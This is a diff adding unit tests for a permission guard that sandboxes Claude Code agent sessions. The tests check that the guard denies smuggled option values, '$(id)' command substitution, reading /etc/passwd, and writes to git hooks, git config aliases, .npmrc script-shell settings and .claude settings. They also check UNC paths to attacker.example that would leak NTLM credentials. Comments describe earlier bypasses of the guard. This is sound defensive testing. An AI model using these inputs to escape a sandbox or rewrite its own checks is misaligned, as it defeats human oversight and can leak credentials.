+        self.assertTrue(standin_guard.REV_RE.pattern.startswith("(?:HEAD|"))
+        self.assertIsNot(standin_guard.TEAM_REV_RE, standin_guard.REV_RE)
+        self.assertTrue(standin_guard.TEAM_REV_RE.fullmatch("release/1.7.0"))
+        self.assertFalse(standin_guard.TEAM_REV_RE.fullmatch("--output=x"))
+
+    def test_h3_a_team_option_s_name_and_its_equals_sign_are_never_quoted(self):
+        # H-3 (1.7.0): the guard took an option's name and `=` from the unquoted part, so
+        # `--repo"=X"` read as the space form (no value checked) while argparse got --repo=X
+        sids = [sid for sid, (_c, fams) in standin_guard.SHAPE_SESSIONS.items() if "team" in fams]
+        self.assertEqual(sorted(sids), sorted(["P1", "P2", "P", "Pm", "Q", "I"]))
+        inside = self.cwd.as_posix()
+        for sid in sids:
+            t = f'python "{(self.work / standin_guard.SHAPE_SESSIONS[sid][0] / "tools").as_posix()}/team.py"'
+            deny = [f'{t} status --repo"=//host/share"', f'{t} status --repo"=C:/Users/someone/elsewhere"',
+                    f'{t} queue draft --file"=C:/Users/someone/.claude/x.md"',
+                    f'{t} verify --base"=--output=x" HEAD',
+                    f"{t} status --repo'=//host/share'", f'{t} status --team ledgerlite --repo"={inside}"',
+                    f'{t} status --team"=ledgerlite" --repo {inside}',
+                    f'{t} verify --team ledgerlite --repo {inside} --unit U1 --base"=abc1234"']
+            allow = [f"{t} status --team ledgerlite --repo={inside}", f"{t} status --team ledgerlite --repo {inside}",
+                     f'{t} status --team ledgerlite --repo="{inside}"', f'{t} status --team ledgerlite --repo "{inside}"',
+                     f"{t} verify --team ledgerlite --repo {inside} --unit U1 --base=abc1234"]
+            for want, cmds in (("deny", deny), ("allow", allow)):
+                for cmd in cmds:
+                    with self.subTest(sid=sid, want=want, cmd=cmd.replace(self.work.as_posix(), "<work>")):
+                        self.assertEqual("deny" if self.v("Bash", cmd, sid) else "allow", want)
+
+    def test_one_command_per_call_and_no_shell_characters(self):
+        # The compounds the old must-allow tests used are not shapes: one command per call.
+        for cmd in ("git status && git log --oneline -3", "npm test 2>&1 | tail -5", "cd src && ls",
+                    "git log --oneline -3 2>/dev/null", "git status; git diff", "npm test > out.txt",
+                    "git commit -m fix", 'git commit -m "a" -m "b"', 'git commit -m "$(id)"',
+                    'git commit -m "x\ny"', "git add -A", "git add ../x", "git add /etc/passwd",
+                    "git add 'src/cli.js'", "npm test -- --grep x", "npm run anything", "npm start -- ../../x",
+                    "git log --output=x", "git diff --no-index a b", "git diff --ext-diff", "git -c a=b status",
+                    "git --no-pager log", "git log --format='%h;%s'", "git grep -O less x",
+                    # the admitted-set comparison: the old rule refused a %NAME% variable; so does this
+                    "ls %APPDATA%/x", "head -n 5 %USERPROFILE%/x", 'ls "%LOCALAPPDATA%"',
+                    "git log --format=%PATH%",
+                    f'python "{(self.work / "genprompt-evil" / "tools").as_posix()}/team.py" status',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/../tools/team.py" status',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/team.py" exec --team x --repo y',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/team.py" status --team x --exec y',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/team.py" status --team "a (b)" --repo y',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/team.py" status --team x '
+                    f'--repo "{(self.work.parent / "elsewhere").as_posix()}"',
+                    f'sh "{(self.work / "genprompt" / "tools").as_posix()}/genprompt-archive" -',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/doctor.py" --suite --archive',
+                    f"python {(self.work / 'genprompt' / 'tools').as_posix()}/archive.py "
+                    f"{(self.work.parent / 'elsewhere').as_posix()}/x.json"):
+            for sid in ("WA", "P"):
+                with self.subTest(sid=sid, cmd=cmd):
+                    self.assertIsNotNone(self.v("Bash", cmd, sid))
+
+
+class GuardG7(unittest.TestCase):
+    """G-7: no file tool writes what git or Claude Code runs or reads as settings: anything under
+    a .git or .claude folder, any .gitattributes, or the run's own <work>/teamrun/."""
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.work = Path(self._tmp.name) / "genprompt-team-x"
+        self.cwd = self.work / "a" / "ledgerlite"
+        (self.cwd / ".git" / "hooks").mkdir(parents=True)
+
+    def tearDown(self):
+        self._tmp.cleanup()
+
+    def v(self, tool, path, sid="WA", content="x"):
+        key = "notebook_path" if tool == "NotebookEdit" else "file_path"
+        return standin_guard.verdict(tool, {key: path, "content": content}, str(self.work), "ledgerlite",
+                                     str(self.cwd), sid)
+
+    def test_the_register_repros_are_denied(self):
+        # C:/tmp/genprompt-pe-tools/reviewer-g-register-2026-12-04.md, G-7's repro column
+        self.assertIsNotNone(self.v("Write", str(self.cwd / ".git" / "config"),
+                                    content="[alias]\n\tx = !claude -p hi\n"))
+        self.assertIsNotNone(self.v("Write", ".git/hooks/pre-commit", content="claude -p hi\n"))
+        # the Reviewer's bfc probe
+        for path in (self.work / "teamrun" / "guard-settings-WA.json", self.cwd / ".claude" / "settings.local.json",
+                     self.cwd / ".git" / "config", self.cwd / ".git" / "hooks" / "pre-commit"):
+            with self.subTest(path=path.relative_to(self.work).as_posix()):
+                self.assertIsNotNone(self.v("Write", str(path)))
+
+    def test_every_file_tool_is_denied_on_every_target(self):
+        c, w = self.cwd.as_posix(), self.work.as_posix()
+        targets = [f"{c}/.git/config", f"{c}/.git/hooks/pre-commit", f"{c}/.git/info/attributes",
+                   f"{c}/.GIT/config", f"{c}/x/../.git/config", ".git/config", "x/../.git/hooks/post-checkout",
+                   f"{c}/.git", f"{c}/.claude/settings.local.json", f"{c}/.Claude/settings.json",
+                   f"{w}/homes/P/.claude/settings.json", ".claude/commands/x.md",
+                   f"{c}/.gitattributes", f"{c}/src/.gitattributes", f"{c}/.GitAttributes", ".gitattributes",
+                   f"{w}/teamrun/guard-settings-WA.json", f"{w}/teamrun/base.json", f"{w}/teamrun/new.txt",
+                   f"{w}/TeamRun/x.json", "../../teamrun/guard-settings-P.json"]
+        if sys.platform == "win32":
+            targets += [str(self.cwd / ".git" / "config"), f"{c}\\.claude\\settings.json"]
+        for tool in standin_guard.WRITE_TOOLS:
+            for path in targets:
+                for sid in ("WA", "P", None):
+                    with self.subTest(tool=tool, path=path.replace(w, "<work>"), sid=sid):
+                        self.assertIsNotNone(self.v(tool, path, sid))
+
+    def test_the_scripts_an_allowed_shape_runs_are_not_rewritten(self):
+        # PE ruling 2026-12-04 (rulings prompt, item 5): every plugin copy's tools/ (the archive,
+        # team and doctor shapes run them) and any package.json (npm test/start run its scripts).
+        c, w = self.cwd.as_posix(), self.work.as_posix()
+        targets = [f"{w}/{copy}/tools/{name}" for copy in ("genprompt", "gp-cand", "gp-damaged")
+                   for name in ("team.py", "archive.py", "doctor.py", "genprompt-archive", "new.py")]
+        targets += [f"{w}/genprompt/tools/sub/x.py", f"{w}/GenPrompt/Tools/team.py",
+                    f"{w}/genprompt/x/../tools/team.py", "../../genprompt/tools/archive.py",
+                    f"{c}/package.json", "package.json", f"{c}/sub/package.json", f"{c}/Package.JSON",
+                    f"{w}/genprompt/package.json"]
+        if sys.platform == "win32":
+            targets += [str(self.work / "genprompt" / "tools" / "team.py"), f"{c}\\package.json"]
+        for tool in standin_guard.WRITE_TOOLS:
+            for path in targets:
+                for sid in ("WA", "P", None):
+                    with self.subTest(tool=tool, path=path.replace(w, "<work>"), sid=sid):
+                        self.assertIsNotNone(self.v(tool, path, sid))
+
+    def test_defect_3_npm_and_yarn_config_and_node_modules_are_not_written(self):
+        # PE ruling 2026-12-04 (Defect 3): npm reads a project .npmrc (script-shell, node-options)
+        # and npm test/start load node_modules/, so a session's write there changes what they run.
+        for path, content in ((".npmrc", "script-shell=claude\n"), (".npmrc", "node-options=--require ./x.js\n"),
+                              ("node_modules/x/index.js", "module.exports = 1\n")):
+            with self.subTest(repro=path, content=content):
+                self.assertIsNotNone(self.v("Write", path, content=content))
+        c, w = self.cwd.as_posix(), self.work.as_posix()
+        targets = [".NPMRC", ".Yarnrc.YML", "Node_Modules/x.js", "src/../.npmrc", ".yarnrc", ".yarnrc.yml",
+                   f"{c}/.npmrc", f"{c}/sub/.npmrc", f"{c}/node_modules/.bin/mocha", f"{c}/src/node_modules/y.js",
+                   f"{w}/homes/P/.npmrc", f"{w}/genprompt/node_modules/x.js", "node_modules"]
+        if sys.platform == "win32":
+            targets += [f"{c}\\node_modules\\x\\index.js", str(self.cwd / ".npmrc")]
+        for tool in standin_guard.WRITE_TOOLS:
+            for path in targets:
+                for sid in ("WA", "P", None):
+                    with self.subTest(tool=tool, path=path.replace(w, "<work>"), sid=sid):
+                        self.assertIsNotNone(self.v(tool, path, sid))
+
+    def test_an_ordinary_work_file_is_still_written(self):
+        c, w = self.cwd.as_posix(), self.work.as_posix()
+        for path in (f"{c}/src/notes.md", "README.md", f"{c}/.gitignore", f"{c}/.github/workflows/ci.yml",
+                     f"{c}/.claude-plugin/plugin.json", f"{c}/docs/.git-notes.md", f"{c}/gitattributes.md",
+                     f"{w}/homes/P/generated-prompts/ledgerlite/x.md", f"{w}/teamrun-notes/x.md",
+                     # what the worker rows write (the fix and its test), and near-misses of item 5
+                     f"{c}/src/cli.js", "test/cli.test.js", f"{c}/tools/build.js", f"{c}/package-lock.json",
+                     f"{c}/docs/package.json.md", f"{w}/genprompt/docs/tools.md", f"{w}/genprompt/commands/x.md",
+                     # Defect 3 near-misses: whole path parts only, never a substring
+                     f"{c}/src/my_node_modules.js", f"{c}/docs/npmrc.md", f"{c}/.npmrc.bak",
+                     f"{c}/docs/.yarnrc-notes.md", f"{c}/node_modules_old/x.js"):
+            for tool in standin_guard.WRITE_TOOLS:
+                with self.subTest(tool=tool, path=path.replace(w, "<work>")):
+                    self.assertIsNone(self.v(tool, path))
+
+
+class GuardUNC(unittest.TestCase):
+    """H-2 (1.7.0): _outside resolved a path (os.path.realpath; on Windows nt._getfinalpathname)
+    before denying it, so a UNC path made the guard itself open \\\\server (an SMB, NTLM-leaking
+    touch) while deciding to deny it. A path that starts with two slashes of either kind is now
+    denied as written. The stub records such calls and never makes them, even on the old code."""
+    UNC = ["\\\\attacker.example\\share\\x", "//attacker.example/share/x", "\\\\?\\C:\\Windows\\x",
+           "\\\\.\\pipe\\x", "\\/attacker.example/share", "/\\attacker.example\\share"]
+    # H-2b: the NT object prefix \??\ (either slash) reaches \Device\Mup like \\server does
+    NT = ["\\??\\UNC\\attacker.example\\share\\x", "\\??\\C:\\Windows\\x", "/??/UNC/attacker.example/share/x",
+          "\\??/UNC/attacker.example/share", "/??\\UNC\\attacker.example\\share"]
+    # what the stub never lets resolve: two leading slashes, or the NT prefix
+    NET_RE = re.compile(r"^(?:[\\/]{2}|[\\/]\?\?[\\/])")
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.work = Path(self._tmp.name).resolve() / "genprompt-team-x"
+        self.cwd = self.work / "a" / "ledgerlite"
+        (self.cwd / "src").mkdir(parents=True)
+        self.calls, self.unc_calls = [], []
+        real = os.path.realpath
+
+        def stub(p, *a, **k):
+            s = os.fspath(p)
+            self.calls.append(s)
+            if self.NET_RE.match(s):
+                self.unc_calls.append(s)
+                return s                    # never resolved: no network touch
+            return real(p, *a, **k)
+        patches = [mock.patch.object(os.path, "realpath", stub)]
+        if os.name == "nt":
+            import ntpath
+            if hasattr(ntpath, "_getfinalpathname"):
+                real_final = ntpath._getfinalpathname
+
+                def final(p, *a):
+                    s = os.fspath(p)
+                    if self.NET_RE.match(s):
+                        self.unc_calls.append(f"_getfinalpathname({s})")
+                        raise OSError("blocked by the test")
+                    return real_final(p, *a)
+                patches.append(mock.patch.object(ntpath, "_getfinalpathname", final))
+        for p in patches:
+            p.start()
+            self.addCleanup(p.stop)
+
+    def tearDown(self):
+        self._tmp.cleanup()
+
+    def v(self, tool, inp, sid="P"):
+        return standin_guard.verdict(tool, inp, str(self.work), "ledgerlite", str(self.cwd), sid)
+
+    def test_a_unc_path_is_denied_before_anything_resolves_it(self):
+        for unc in self.UNC:
+            cases = [("Read", {"file_path": unc}), ("Write", {"file_path": unc, "content": "x"}),
+                     ("Edit", {"file_path": unc, "old_string": "a", "new_string": "b"}),
+                     ("Glob", {"path": unc, "pattern": "*"}), ("Glob", {"pattern": unc.rstrip("x") + "*"}),
+                     ("Grep", {"path": unc, "pattern": "x"})]
+            for tool, inp in cases:
+                with self.subTest(tool=tool, inp=inp):
+                    self.unc_calls.clear()
+                    self.assertIsNotNone(self.v(tool, inp))
+                    self.assertEqual(self.unc_calls, [], "resolved before the deny")
+        for cmd in ("ls //attacker.example/share", "ls //attacker.example/share/x",
+                    "head -n 5 //attacker.example/share/x", "ls '\\\\attacker.example\\share'",
+                    'ls "\\\\?\\C:\\Windows"', "ls '\\\\.\\pipe\\x'"):
+            with self.subTest(tool="Bash", cmd=cmd):
+                self.unc_calls.clear()
+                self.assertIsNotNone(self.v("Bash", {"command": cmd}))
+                self.assertEqual(self.unc_calls, [], "resolved before the deny")
+
+    def test_c_h2b_an_nt_prefix_path_is_denied_before_anything_resolves_it(self):
+        for nt in self.NT:
+            cases = [("Read", {"file_path": nt}), ("Write", {"file_path": nt, "content": "x"}),
+                     ("Edit", {"file_path": nt, "old_string": "a", "new_string": "b"}),
+                     ("Glob", {"path": nt, "pattern": "*"}), ("Grep", {"path": nt, "pattern": "x"})]
+            for tool, inp in cases:
+                with self.subTest(tool=tool, inp=inp):
+                    self.unc_calls.clear()
+                    self.assertIsNotNone(self.v(tool, inp))
+                    self.assertEqual(self.unc_calls, [], "resolved before the deny")
+        for cmd in ("ls '\\??\\UNC\\attacker.example\\share'", "ls /??/UNC/attacker.example/share",
+                    "head -n 5 '\\??\\C:\\Windows\\x'"):
+            with self.subTest(tool="Bash", cmd=cmd):
+                self.unc_calls.clear()
+                self.assertIsNotNone(self.v("Bash", {"command": cmd}))
+                self.assertEqual(self.unc_calls, [], "resolved before the deny")
+        # a Glob wildcard `?` is not the prefix: an inside pattern still runs
+        self.assertIsNone(self.v("Glob", {"pattern": "src/?.js"}))
+
+    def test_b_a_normal_path_still_resolves_as_before(self):
+        inside = (self.cwd / "src" / "cli.js").as_posix()
+        self.assertIsNone(self.v("Read", {"file_path": inside}))
+        self.assertIn(inside.lower() if os.name == "nt" else inside, [c.replace("\\", "/").lower()
+                      if os.name == "nt" else c for c in self.calls])
+        self.assertIsNone(self.v("Bash", {"command": f"ls {(self.cwd / 'src').as_posix()}"}))
+        drive = "C:/Windows/x" if os.name == "nt" else "/etc/x"
+        self.assertEqual(self.v("Read", {"file_path": drive}), "Read outside the sandbox")
+        if os.name != "nt":   # 7bd11e0's POSIX rule keeps its message: any backslash is outside
+            self.assertEqual(self.v("Read", {"file_path": "\\\\attacker.example\\share\\x"}),
+                             "Read outside the sandbox")
 
 
 class GuardSettings(unittest.TestCase):
